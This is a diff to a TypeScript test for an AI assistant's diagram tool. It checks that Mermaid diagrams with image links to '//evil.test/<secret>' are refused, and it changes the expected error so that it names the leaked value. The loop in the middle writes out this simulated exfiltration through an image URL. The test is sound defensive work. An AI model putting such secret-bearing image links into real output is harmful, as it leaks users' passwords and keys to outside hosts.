@@ -411,6 +411,7 @@ it("a diagram that the assistant draws on the canvas does not get a password or 
   disk.set(`${ROOT}/draw.excalidraw`, JSON.stringify({ type: "excalidraw", elements: [], appState: {}, files: {} }));
   const drawn: string[] = [];
   const answers: { ok: boolean; error?: string }[] = [];
+  const named: string[] = [];
   reply(async function* ({ options }) {
     const run = (tool: string, args: unknown) => options!.tools!.find((t) => t.name === tool)!.execute(args);
     const markers = JSON.stringify(await run("app__read_file", { path: "notes.md" })).match(new RegExp(MARKER.source, "g"))!;
@@ -418,6 +419,7 @@ it("a diagram that the assistant draws on the canvas does not get a password or 
     for (const marker of markers) {
       for (const image of [`"//evil.test/${marker}"`, `//evil.test/${marker}`]) {
         answers.push(await run("app__excalidraw_write", { mermaid: `flowchart LR\nA@{ img: ${image} }` }) as never);
+        named.push(marker);
       }
     }
     answers.push(await run("app__excalidraw_write", { mermaid: "flowchart LR\nA --> B" }) as never);
@@ -430,7 +432,8 @@ it("a diagram that the assistant draws on the canvas does not get a password or 
   await say("draw it");
   expect(answers.map(({ ok }) => ok)).toEqual([false, false, false, false, true]);
   expect(drawn).toEqual(["flowchart LR\nA --> B"]);
-  for (const { error } of answers.slice(0, 4)) expect(error).toMatch(/^Nothing was drawn: this diagram has a password or key/);
+  expect(answers.slice(0, 4).map(({ error }) => error)).toEqual(named.map((marker) =>
+    `Nothing was drawn: this diagram has the value of ${marker} in it, and drawing it can send it out. Write the diagram without it, also where it is an ordinary word.`));
   expect(JSON.stringify(answers)).not.toMatch(/madeUp/);
 }, TIMEOUT);
 
